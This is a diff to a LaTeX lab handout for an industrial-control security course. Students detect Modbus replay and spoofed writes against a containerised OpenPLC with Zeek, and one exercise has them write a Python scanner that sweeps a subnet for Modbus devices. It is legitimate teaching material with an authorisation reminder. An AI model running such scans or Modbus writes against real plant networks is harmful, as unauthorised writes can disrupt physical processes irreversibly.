+jq -r '[(.ts | todate), .msg] | @tsv' notice.log | tail -4
 \end{lstlisting}
-\textit{Expected output (abridged):}
+\textit{Expected output (your times):}
 \begin{lstlisting}
-{"note":"ModbusWatch::Unsolicited_Write",
- "msg":"Modbus write from 172.28.0.20 to 172.28.0.10 (FC=5)", ... }
+2026-12-24T21:54:06Z  Modbus write from 172.18.0.100 to 172.18.0.3 (FC=6)
+2026-12-24T21:54:17Z  Modbus write from 172.18.0.100 to 172.18.0.3 (FC=6)
+...
 \end{lstlisting}
-Convert the Unix epoch in the \texttt{ts} field to a human
-timestamp (UTC):
-\begin{lstlisting}[language=bash]
-docker compose exec zeek jq -r '.ts | todate' notice.log | head -1
-\end{lstlisting}
-This is the timestamp you would hand to the on-call analyst.
+These are the timestamps you would hand to the on-call analyst. Note
+what is missing: \texttt{modbus.log} does not say \emph{which} register
+or \emph{what} value. From Zeek alone, \texttt{stop} and \texttt{run}
+look the same; the pcap of Step 2.3 tells them apart.
 \end{stepbox}
 
-\begin{stepbox}{5.3 -- Was the \emph{replay} from Part~3 detected?}\raggedright
-Re-examine \texttt{modbus.log} \emph{without} the
-\texttt{WRITE} filter. The replay traffic is plain
-\texttt{READ\_HOLDING\_REGISTERS} -- function code 3 -- so it slips
-past the write-only notice rule completely. To catch the replay
-you would need a behaviour rule, not a protocol rule: ``the same
-client opens a fresh TCP session and sends the exact same
-sequence of transaction IDs we saw an hour ago.''
+\needspace{20\baselineskip}
+\begin{stepbox}{5.3 -- Were the replays detected?}\raggedright
+The replayed reads of Step 3.1 are plain \texttt{READ\_HOLDING\_REGISTERS}
+-- function code 3 -- so they slip past the write-only notice rule
+completely. The replayed stop of Step 3.2 \emph{was} flagged, but only
+as one more FC~6 write, indistinguishable from the original. To catch
+a replay you need a behaviour rule, not a protocol rule. Look at your
+connections to the PLC:
+\begin{lstlisting}[language=bash]
+jq -r 'select(."id.resp_p"==502 and ."id.orig_h"=="172.18.0.100")
+  | [(.ts | todate), (.duration*100 | round / 100), .orig_pkts] | @tsv' \
+  conn.log | tail -8
+\end{lstlisting}
+\textit{Expected (abridged):} the poll loop is one connection of about
+55\,s and 116 packets; the read replay one of about 1.6\,s and 64
+packets: the same requests, one every 50\,ms instead of every 2\,s.
 
 \emph{Real-world anchor:} this is the exact gap that lets
 Volt Typhoon's living-off-the-land operators stay invisible for
@@ -501,51 +507,54 @@ detection has to be behavioural (CISA \emph{AA24-038A},
 7~Feb 2024).
 \end{stepbox}
 
+\begin{stepbox}{5.4 -- Did Zeek see the lying telemetry?}
+\begin{lstlisting}[language=bash]
+jq -c 'select(."id.resp_h"=="172.18.0.30")' conn.log | wc -l
+\end{lstlisting}
+\textit{Expected:} \texttt{0}. The sensor sits at the PLC; your fake
+MQTT messages went from \texttt{.100} to the broker (\texttt{.30}) and
+never passed it. A sensor only sees what crosses its link: the stop
+was detected, the deception was not.
+\end{stepbox}
+
 % --------------------------------------------------------------------
 \needspace{8\baselineskip}
 \section*{Part 6 -- Stretch: Conpot-style scanner}
 
 \begin{stepbox}{6.1 -- Optional: write a mini-Shodan}
 For groups that finish early. Build a one-file scanner that walks
-the \texttt{172.28.0.0/24} subnet, finds anything listening on
-port~502, asks each device for its Modbus identification, and
-prints a report. This is, in miniature, what Shodan does
-continuously against the whole IPv4 Internet.
+the \texttt{172.18.0.0/24} lab network, finds anything listening on
+port~502, asks each device for its Modbus identification (function
+code 43), and prints a report. This is, in miniature, what Shodan
+does continuously against the whole IPv4 Internet. Save as
+\texttt{/tmp/mini\_shodan.py}:
 \par\noindent\begin{minipage}{\linewidth}\vspace*{\medskipamount}
-\begin{lstlisting}[language=bash]
-docker compose exec student bash -c 'cat >/tmp/mini_shodan.py <<"PY"
+\begin{lstlisting}[language=Python]
 import ipaddress, socket
 from pymodbus.client import ModbusTcpClient
-from pymodbus.mei_message import ReadDeviceInformationRequest
-SUBNET = "172.28.0.0/24"
-for ip in ipaddress.ip_network(SUBNET).hosts():
+
+for ip in ipaddress.ip_network("172.18.0.0/24").hosts():
     ip = str(ip)
-    s = socket.socket(); s.settimeout(0.2)
-    try:
-        s.connect((ip, 502))
-    except Exception:
+    try:                                       # anything on 502/tcp?
+        socket.create_connection((ip, 502), timeout=0.2).close()
+    except OSError:
         continue
-    finally:
-        s.close()
     c = ModbusTcpClient(ip, port=502, timeout=1); c.connect()
-    rr = c.execute(ReadDeviceInformationRequest(slave=1))
-    vendor = product = rev = "?"
-    if not rr.isError():
-        info = getattr(rr, "information", {}) or {}
-        vendor  = (info.get(0) or b"?").decode(errors="replace")
-        product = (info.get(1) or b"?").decode(errors="replace")
-        rev     = (info.get(2) or b"?").decode(errors="replace")
-    print(f"{ip:15s}  502/tcp open  modbus  "
-          f"vendor={vendor!r} product={product!r} rev={rev!r}")
+    rr = c.read_device_information(device_id=1)    # FC 43 / 14
+    info = {} if rr.isError() else rr.information
+    who = [info.get(k, b"?").decode(errors="replace") for k in (0, 1, 2)]
+    print(f"{ip:13s} 502/tcp open  modbus  "
+          f"vendor={who[0]!r} product={who[1]!r} rev={who[2]!r}")
     c.close()
-PY
-python3 /tmp/mini_shodan.py'
 \end{lstlisting}
 \end{minipage}\par
-\textit{Expected output} (one line, after about a minute):
+\begin{lstlisting}[language=bash]
+python3 /tmp/mini_shodan.py
+\end{lstlisting}
+\textit{Expected output} (one line on screen, after about 50\,s):
 \begin{lstlisting}
-172.28.0.10      502/tcp open  modbus
-                 vendor='?' product='?' rev='?'
+172.18.0.3    502/tcp open  modbus
+              vendor='?' product='?' rev='?'
 \end{lstlisting}
 The question marks are the finding: OpenPLC has no function code 43,
 so the scanner learns ``Modbus is here'' but not what it is. Many
@@ -558,32 +567,33 @@ of a low-skill actor weaponising exactly this output -- scan
 \end{stepbox}
 
 % --------------------------------------------------------------------
-\section*{Bring the stack down}
+\section*{Bring the lab down}
 
 \begin{stepbox}{Cleanup}
-Still in \texttt{bachelor/labs/\_stack}:
+Make sure the plant runs (\texttt{modbus\_read.py} shows
+\texttt{stop 0}). Then, on your computer in
+\texttt{bachelor/labs/\_stack}:
 \begin{lstlisting}[language=bash]
-docker compose down -v
+./lab reset      # back to the start state, removes the Zeek logs
+./lab down       # or leave it up for the next lab
 \end{lstlisting}
-This removes the containers -- and with them the latched motor and
-the values in registers 0 and~1 -- and \texttt{-v} also removes the
-named volumes, so the next lab starts from a clean slate. The
-\texttt{captures/} and \texttt{zeek-logs/} folders stay on the host.
+\texttt{./lab reset} keeps \texttt{captures/}, so your
+\texttt{lab05.pcap} stays.
 \end{stepbox}
 
 % --------------------------------------------------------------------
 \begin{deliverbox}
 Hand in a single PDF / markdown file containing:
 \begin{enumerate}\setlength{\itemsep}{1pt}
-  \item The nmap output from Step~1.1 with the open ports highlighted.
-  \item The baseline coil/register read from Step~2.1.
-  \item The first 10 lines of \texttt{modbus.log} during the replay
-        (Part~3) -- annotate the function code.
-  \item One screenshot of the OpenPLC \emph{Monitoring} page during
-        the spoofing run (Step~4.1) and a short explanation of why the
-        \texttt{Lamp} lie only flickers on an HMI that samples twice
-        a second, and what an attacker would have to change to make
-        it stick.
+  \item The nmap output from Step~1.1 with the open ports highlighted
+        and one line per port on what it is.
+  \item The baseline from Step~2.3: who reads, who writes, how often.
+  \item The output of both replays (Part~3) and one sentence on why
+        the recorded stop still worked.
+  \item The dashboard transcript from Step~4.2 next to a screenshot of
+        the HMI taken at the same time, and a short explanation of why
+        the lie only flickers and what an attacker would have to change
+        to make it stick.
   \item The \texttt{notice.log} excerpt from Step~5.2 with the
         human-readable timestamp of the first malicious write.
   \item A 5-line answer to: \emph{Which of the three Stuxnet shapes
@@ -597,13 +607,12 @@ Hand in a single PDF / markdown file containing:
 % --------------------------------------------------------------------
 \begin{warnbox}
 \textbf{Authorisation reminder.} Every command in this lab is legal
-because the target is a container you started, on a private bridge
-network on your own host. The instant the destination changes --
-even to a friend's PLC, even with permission given verbally --
-you need written authorisation and a scoped engagement. For OT in
-particular, also make sure a process engineer is in the loop:
-\emph{Modbus has no rollback.} A write commits the moment the PLC
-acknowledges it.
+because the target is a container you started, on an internal network
+on your own computer. The instant the destination changes -- even to a
+friend's PLC, even with permission given verbally -- you need written
+authorisation and a scoped engagement. For OT in particular, also make
+sure a process engineer is in the loop: \emph{Modbus has no rollback.}
+A write commits the moment the PLC acknowledges it.
 \end{warnbox}
 
 \end{document}
